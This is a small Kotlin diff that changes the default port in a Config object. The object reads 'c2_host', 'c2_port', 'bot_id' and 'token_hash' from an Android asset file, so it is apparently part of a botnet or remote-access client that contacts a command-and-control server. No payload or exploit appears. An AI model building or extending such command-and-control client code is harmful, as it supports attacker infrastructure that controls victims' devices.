@@ -5,7 +5,7 @@ import org.json.JSONObject
 
 object Config {
     var host: String      = ""
-    var port: Int         = 26720
+    var port: Int         = 25947
     var botId: String     = ""
     var genId: String     = ""
     var tokenHash: String = ""
@@ -18,7 +18,7 @@ object Config {
             val txt = ctx.assets.open("config.json").bufferedReader().use { it.readText() }
             val j   = JSONObject(txt)
             host      = j.optString("c2_host",     "")
-            port      = j.optInt  ("c2_port",      26720)
+            port      = j.optInt  ("c2_port",      25947)
             botId     = j.optString("bot_id",      "")
             genId     = j.optString("gen_id",      "")
             tokenHash = j.optString("token_hash",  "")
